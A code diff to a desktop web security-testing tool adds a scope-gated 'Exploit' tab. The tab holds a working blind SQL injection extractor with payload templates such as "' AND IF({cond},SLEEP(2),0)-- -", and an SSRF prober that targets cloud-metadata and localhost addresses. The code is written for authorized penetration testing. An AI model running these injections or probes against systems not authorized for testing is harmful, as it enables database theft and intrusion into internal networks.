@@ -9,7 +9,7 @@ from __future__ import annotations
 
 import json
 from html import escape
-from urllib.parse import urlparse
+from urllib.parse import quote, urlparse
 
 from PySide6.QtCore import QTimer, Qt
 from PySide6.QtGui import QGuiApplication
@@ -18,6 +18,10 @@ from PySide6.QtWidgets import QButtonGroup, QCheckBox, QComboBox, QFileDialog, Q
 from .common import HeaderHighlighter, _format_response, _pane, mono
 from ..security import reqexport, tools
 from ..widgets import SkeletonOverlay, WrapRow
+
+
+class _Cancelled(Exception):
+    """Raised inside an exploit oracle when the user presses Stop, to unwind the extraction loop."""
 
 
 # =================================================================== Tools
@@ -42,7 +46,8 @@ class ToolsTab(QWidget):
         self._tool_names = []
         for name, builder in (("Repeater", self._repeater), ("Decoder", self._decoder), ("JWT", self._jwt),
                               ("Hash", self._hash), ("Comparer", self._comparer), ("Sequencer", self._sequencer),
-                              ("Match & Replace", self._rewrite), ("AI Triage", self._triage)):
+                              ("Match & Replace", self._rewrite), ("Exploit", self._exploit),
+                              ("AI Triage", self._triage)):
             self._stack.addWidget(builder())
             self._tool_names.append(name)
             b = QPushButton(name.replace("&", "&&"), objectName="ToolChip")
@@ -148,6 +153,294 @@ class ToolsTab(QWidget):
                 self.tr_out.setHtml(f"<p style='color:#da1e28'><b>{escape(head)}</b> — {escape(reason)}</p>"
                                     "<p style='color:#8d8d8d'>Check Settings → General → AI model (Test connection).</p>")
         self.win.runner.run(lambda: triage.triage_with(cfg, content, scope), done)
+
+    # ---------------------------------------------------------------- Exploit (proof-of-impact, scope-gated)
+    def _exploit(self):
+        from ..security import exploit
+        w = QWidget()
+        v = QVBoxLayout(w)
+        v.setSpacing(6)
+        # Authorization box — the legal notice + an explicit per-engagement confirmation gate.
+        box = QWidget(objectName="ExploitGate")
+        box.setStyleSheet("#ExploitGate{border:1px solid #da1e28;border-radius:6px;"
+                          "background:rgba(218,30,40,0.06);} #ExploitGate QLabel{background:transparent;}")
+        bv = QVBoxLayout(box)
+        bv.setContentsMargins(10, 8, 10, 8)
+        notice = QLabel("⚠ " + exploit.LEGAL_NOTICE)
+        notice.setWordWrap(True)
+        bv.addWidget(notice)
+        self.exp_scope = QLabel("")
+        self.exp_scope.setWordWrap(True)
+        self.exp_scope.setObjectName("Muted")
+        bv.addWidget(self.exp_scope)
+        self.exp_ok = QCheckBox("I am authorized to test this target in the current engagement")
+        self.exp_ok.toggled.connect(self._exp_sync)
+        bv.addWidget(self.exp_ok)
+        v.addWidget(box)
+
+        top = QHBoxLayout()
+        top.addWidget(QLabel("Proof"))
+        self.exp_mode = QComboBox()
+        self.exp_mode.addItems(["SQLi — blind data extraction", "SSRF — prove internal reach"])
+        self.exp_mode.currentIndexChanged.connect(lambda i: self.exp_stack.setCurrentIndex(i))
+        top.addWidget(self.exp_mode)
+        use = QPushButton("Use current page")
+        use.clicked.connect(self._exp_use_current)
+        top.addWidget(use)
+        top.addStretch(1)
+        v.addLayout(top)
+
+        # Shared request template — mark the injection/target point with § .
+        self.exp_method = QComboBox()
+        self.exp_method.addItems(["GET", "POST", "PUT", "PATCH", "DELETE"])
+        self.exp_method.setEditable(True)
+        self.exp_url = mono(QLineEdit())
+        self.exp_url.setPlaceholderText("https://target/item?id=§   — put § where the payload goes")
+        self.exp_url.textChanged.connect(lambda _t: self._exp_sync())
+        r1 = QHBoxLayout()
+        r1.addWidget(self.exp_method)
+        r1.addWidget(self.exp_url, 1)
+        v.addLayout(r1)
+        self.exp_headers = mono(QPlainTextEdit())
+        self.exp_headers.setPlaceholderText("Header: value (one per line) — § may appear here too")
+        self.exp_headers.setMaximumHeight(60)
+        v.addWidget(self.exp_headers)
+        self.exp_body = mono(QPlainTextEdit())
+        self.exp_body.setPlaceholderText("Request body — § may appear here too (e.g. a POST parameter)")
+        self.exp_body.setMaximumHeight(60)
+        v.addWidget(self.exp_body)
+
+        self.exp_stack = QStackedWidget()
+        self.exp_stack.addWidget(self._exp_sqli_cfg())
+        self.exp_stack.addWidget(self._exp_ssrf_cfg())
+        v.addWidget(self.exp_stack)
+
+        run = QHBoxLayout()
+        self.exp_run = QPushButton("Run proof")
+        self.exp_run.setObjectName("Primary")
+        self.exp_run.clicked.connect(self._exp_run)
+        self.exp_stop = QPushButton("Stop")
+        self.exp_stop.setEnabled(False)
+        self.exp_stop.clicked.connect(lambda: setattr(self, "_exp_cancel", True))
+        self.exp_add = QPushButton("Add to findings")
+        self.exp_add.setEnabled(False)
+        self.exp_add.clicked.connect(self._exp_add_finding)
+        run.addWidget(self.exp_run)
+        run.addWidget(self.exp_stop)
+        run.addStretch(1)
+        run.addWidget(self.exp_add)
+        v.addLayout(run)
+        self.exp_out = QTextBrowser()
+        self.exp_out.setOpenLinks(False)
+        v.addWidget(self.exp_out, 1)
+        self.exp_busy = SkeletonOverlay(self.exp_out)
+        self._exp_cancel = False
+        self._exp_result = None
+        self._exp_sync()
+        return w
+
+    def _exp_sqli_cfg(self):
+        from ..security import exploit
+        w = QWidget()
+        g = QVBoxLayout(w)
+        g.setContentsMargins(0, 0, 0, 0)
+        row = QHBoxLayout()
+        row.addWidget(QLabel("DBMS"))
+        self.exp_dbms = QComboBox()
+        self.exp_dbms.addItems(list(exploit.SQLI_DBMS.keys()))
+        row.addWidget(self.exp_dbms)
+        row.addWidget(QLabel("Extract"))
+        self.exp_what = QComboBox()
+        self.exp_what.addItems(["banner", "user", "db"])
+        row.addWidget(self.exp_what)
+        row.addStretch(1)
+        g.addLayout(row)
+        self.exp_inj = mono(QLineEdit("' AND {cond}-- -"))
+        self.exp_inj.setToolTip("Injection template; {cond} is replaced with the boolean oracle expression. "
+                                "For time-based, use e.g.  ' AND IF({cond},SLEEP(2),0)-- -")
+        g.addWidget(self.exp_inj)
+        orc = QHBoxLayout()
+        orc.addWidget(QLabel("TRUE when response"))
+        self.exp_orc = QComboBox()
+        self.exp_orc.addItems(["contains text", "status is", "slower than (ms)"])
+        orc.addWidget(self.exp_orc)
+        self.exp_orc_val = mono(QLineEdit())
+        self.exp_orc_val.setPlaceholderText("marker text / 200 / 1500")
+        orc.addWidget(self.exp_orc_val, 1)
+        g.addLayout(orc)
+        hint = QLabel("Encodes the payload for the URL automatically. Recovers a read-only value "
+                      "(version/user/db) one character at a time — proof, not mass data.")
+        hint.setObjectName("Muted")
+        hint.setWordWrap(True)
+        g.addWidget(hint)
+        self.exp_enc = QCheckBox("URL-encode the payload")
+        self.exp_enc.setChecked(True)
+        g.addWidget(self.exp_enc)
+        return w
+
+    def _exp_ssrf_cfg(self):
+        w = QWidget()
+        g = QVBoxLayout(w)
+        g.setContentsMargins(0, 0, 0, 0)
+        self.exp_oob = mono(QLineEdit())
+        self.exp_oob.setPlaceholderText("OOB canary URL (optional) — copy one from the OOB Interactions tab")
+        g.addWidget(self.exp_oob)
+        hint = QLabel("Points a confirmed SSRF at an out-of-band canary and at cloud-metadata / localhost "
+                      "targets, then reports which answered — proof the server reaches internal networks. "
+                      "Put § where the URL goes in the request above.")
+        hint.setObjectName("Muted")
+        hint.setWordWrap(True)
+        g.addWidget(hint)
+        return w
+
+    def _exp_host(self) -> str:
+        return urlparse(self.exp_url.text().strip()).hostname or ""
+
+    def _exp_sync(self):
+        """Keep the authorization state and Run button in step with scope + the confirmation checkbox."""
+        from ..security import exploit
+        host = self._exp_host()
+        allowed, reason = exploit.authorize(getattr(self.win, "engagement", None), host)
+        if allowed:
+            self.exp_scope.setText(f"✓ “{host}” is in scope. Proof will be recorded.")
+        else:
+            self.exp_scope.setText("⛔ " + reason)
+        self.exp_run.setEnabled(bool(allowed and self.exp_ok.isChecked()))
+
+    def _exp_use_current(self):
+        view = self.win.current_view()
+        url = view.url().toString() if view else ""
+        if url.startswith(("http://", "https://")):
+            self.exp_url.setText(url)
+
+    def _exp_oracle(self, cfg, cond: str):
+        """Issue one injected request and return the boolean the oracle reports. Raises _Cancelled on Stop."""
+        if self._exp_cancel:
+            raise _Cancelled()
+        payload = cfg["inj"].replace("{cond}", cond)
+        if cfg["enc"]:
+            payload = quote(payload, safe="")
+        marker = "§"
+        url = cfg["url"].replace(marker, payload)
+        headers = cfg["headers"].replace(marker, payload)
+        body = cfg["body"].replace(marker, payload)
+        cfg["count"][0] += 1
+        r = tools.timed_request(cfg["method"], url, tools.parse_headers(headers), body,
+                                cfg["proxies"], cfg["verify"])
+        kind, val = cfg["orc_kind"], cfg["orc_val"]
+        if kind == "contains text":
+            return val in r["body"]
+        if kind == "status is":
+            return str(r["status"]) == val.strip()
+        return r["ms"] > float(val or "0")   # slower than (ms) — time-based
+
+    def _exp_run(self):
+        from ..security import exploit
+        host = self._exp_host()
+        allowed, reason = exploit.authorize(getattr(self.win, "engagement", None), host)
+        if not (allowed and self.exp_ok.isChecked()):
+            QMessageBox.warning(self, "Not authorized", reason or "Tick the authorization box first.")
+            return
+        mode = self.exp_mode.currentIndex()
+        cfg = {"method": self.exp_method.currentText(), "url": self.exp_url.text().strip(),
+               "headers": self.exp_headers.toPlainText(), "body": self.exp_body.toPlainText(),
+               "proxies": self.win.proxies(), "verify": self.win.verify_tls(), "count": [0]}
+        if "§" not in (cfg["url"] + cfg["headers"] + cfg["body"]):
+            QMessageBox.warning(self, "No injection point", "Mark where the payload goes with § in the URL, "
+                                "headers or body.")
+            return
+        self._exp_cancel = False
+        self._exp_result = None
+        self.exp_add.setEnabled(False)
+        self.exp_run.setEnabled(False)
+        self.exp_stop.setEnabled(True)
+        self.exp_busy.start("Running proof — sending probes…")
+        if mode == 0:
+            cfg.update(dbms=self.exp_dbms.currentText(), what=self.exp_what.currentText(),
+                       inj=self.exp_inj.text(), enc=self.exp_enc.isChecked(),
+                       orc_kind=self.exp_orc.currentText(), orc_val=self.exp_orc_val.text())
+            self.win.runner.run(lambda: self._exp_sqli_work(cfg), self._exp_done)
+        else:
+            cfg.update(oob=self.exp_oob.text().strip())
+            self.win.runner.run(lambda: self._exp_ssrf_work(cfg), self._exp_done)
+
+    def _exp_sqli_work(self, cfg) -> dict:
+        from ..security import exploit
+        d = exploit.SQLI_DBMS[cfg["dbms"]]
+        expr = exploit.sqli_probe_expr(cfg["dbms"], cfg["what"])
+        length_expr = d["length"].format(expr=expr)
+        # Calibrate: the oracle must tell a true condition from a false one, or extraction is meaningless.
+        if not self._exp_oracle(cfg, "1=1") or self._exp_oracle(cfg, "1=2"):
+            return {"ok": False, "title": "SQLi proof",
+                    "evidence": "The oracle could not tell a TRUE condition (1=1) from a FALSE one (1=2). "
+                                "Check the injection point (§), the injection template, and the TRUE-when rule.",
+                    "count": cfg["count"][0]}
+        length_gt = lambda n: self._exp_oracle(cfg, f"{length_expr}>{n}")
+        code_gt = lambda i, v: self._exp_oracle(cfg, f"{d['asc'].format(expr=expr, i=i)}>{v}")
+        value = exploit.recover_string(length_gt, code_gt, max_len=64)
+        ev = (f"Blind SQL injection confirmed and {cfg['what']} extracted read-only from the {cfg['dbms']} "
+              f"database:\n\n    {cfg['what']} = {value!r}\n\nvia {cfg['count'][0]} boolean probes "
+              f"(template: {cfg['inj']}). This is proof of impact — no data was altered or dumped at scale.")
+        return {"ok": bool(value), "title": f"SQL injection — {cfg['what']} extracted ({cfg['dbms']})",
+                "evidence": ev, "data": {"value": value, "dbms": cfg["dbms"], "what": cfg["what"]},
+                "severity": "high", "count": cfg["count"][0], "url": cfg["url"]}
+
+    def _exp_ssrf_work(self, cfg) -> dict:
+        from ..security import exploit
+        rows, reached = [], []
+        for t in exploit.ssrf_proof_targets(cfg["oob"] or None):
+            if self._exp_cancel:
+                break
+            tgt = quote(t["url"], safe="") if cfg.get("enc", True) else t["url"]
+            url = cfg["url"].replace("§", tgt)
+            headers = cfg["headers"].replace("§", tgt)
+            body = cfg["body"].replace("§", tgt)
+            cfg["count"][0] += 1
+            try:
+                r = tools.timed_request(cfg["method"], url, tools.parse_headers(headers), body,
+                                        cfg["proxies"], cfg["verify"])
+                hit = r["status"] == 200 and r["len"] > 0
+                rows.append(f"{'✓' if hit else '·'} {t['name']}: HTTP {r['status']}, {r['len']} bytes, "
+                            f"{int(r['ms'])} ms — {t['impact']}")
+                if hit:
+                    reached.append(t["name"])
+            except Exception as e:  # noqa: BLE001
+                rows.append(f"· {t['name']}: no response ({e}) — {t['impact']}")
+        oob_note = ("\n\nAlso check the OOB Interactions tab: a hit on the canary proves SSRF even with no "
+                    "response shown." if cfg["oob"] else "")
+        ev = ("SSRF proof — the server was asked to fetch internal targets:\n\n  " + "\n  ".join(rows)
+              + oob_note)
+        return {"ok": bool(reached), "title": "SSRF — internal target reached" if reached else "SSRF proof attempt",
+                "evidence": ev, "data": {"reached": reached}, "severity": "high",
+                "count": cfg["count"][0], "url": cfg["url"]}
+
+    def _exp_done(self, ok, res):
+        self.exp_busy.stop()
+        self.exp_stop.setEnabled(False)
+        self._exp_sync()
+        if not ok:
+            if isinstance(res, _Cancelled):
+                self.exp_out.setHtml("<p style='color:#8d8d8d'>Stopped.</p>")
+            else:
+                self.exp_out.setHtml(f"<pre style='color:#da1e28'>Error: {escape(str(res))}</pre>")
+            return
+        self._exp_result = res
+        col = "#24a148" if res["ok"] else "#8d8d8d"
+        head = "✓ Proven" if res["ok"] else "Not proven"
+        self.exp_out.setHtml(
+            f"<p style='color:{col}'><b>{head}</b> — {escape(res['title'])} "
+            f"<span style='color:#8d8d8d'>({res.get('count', 0)} requests)</span></p>"
+            f"<pre style='white-space:pre-wrap'>{escape(res['evidence'])}</pre>")
+        self.exp_add.setEnabled(bool(res["ok"]))
+
+    def _exp_add_finding(self):
+        res = self._exp_result
+        if not res:
+            return
+        self.win.add_finding_dialog(title=res["title"], severity=res.get("severity", "high"),
+                                    url=res.get("url", ""),
+                                    description="Confirmed by Wyrm's proof-of-impact exploitation (scope-gated).",
+                                    evidence=res["evidence"])
 
     # ---------------------------------------------------------------- Comparer
     def _comparer(self):
